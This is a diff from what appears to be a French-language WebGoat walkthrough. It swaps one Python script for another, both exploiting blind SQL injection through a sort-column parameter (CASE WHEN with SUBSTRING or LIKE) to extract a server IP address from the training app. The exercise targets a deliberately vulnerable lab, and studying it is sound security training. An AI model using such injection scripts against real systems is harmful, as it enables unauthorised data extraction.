@@ -362,37 +362,23 @@ try {
 *   On tombe sur une page d'erreur, on a tout pour écrire le script maintenant.
   
 ```python
-import json  
-import requests  
-  
-def sql_injection_mitigation_10():  
-	 index = 0  
-  
-	 headers = {  
-		 'Cookie': COOKIE,
-	 }  
-  
-	 while True:  
-		 payload = '(CASE WHEN (SELECT ip FROM servers WHERE hostname=\'webgoat-prd\') LIKE \'{}.%\' THEN id ELSE hostname END)'.format(index)  
-  
-		 r = requests.get('http://host:port/WebGoat/SqlInjection/servers?column=' + payload, headers=headers)  
-  
-		 try:  
-			 response = json.loads(r.text)  
-		 except:  
-			 print("Wrong JSESSIONID, find it by looking at your requests once logged in.")  
-			 return  
-  
-		 if response[0]['id'] == '1':  
-			 print('webgoat-prd IP: {}.130.219.202'.format(index))  
-			 return  
-		 else:  
-			 index += 1  
-			 if index > 255:  
-				 print("No IP found")  
-				 return  
-  
-sql_injection_mitigation_10()
+import requests
+
+headers = {"Cookie": COOKIE}
+
+def find_ip():
+    ip = ""
+    for idx in range(1, 4):
+        for i in range(0, 10):
+            col = f"(CASE WHEN (SELECT COUNT(*) FROM servers WHERE status = 'out of order' AND SUBSTRING(ip, {idx}, 1) = '{i}') = 1 THEN id ELSE description END)"
+            url = f"http://localhost:8080/WebGoat/SqlInjectionMitigations/servers?column={col}"
+
+            r = requests.get(url, headers=headers)
+            if r.json()[0]["id"] == "1":
+                ip += str(i)
+    return ip + ".130.219.202"
+
+print(find_ip())
 ```
 
 #### **(A2) Broken Authentification:**
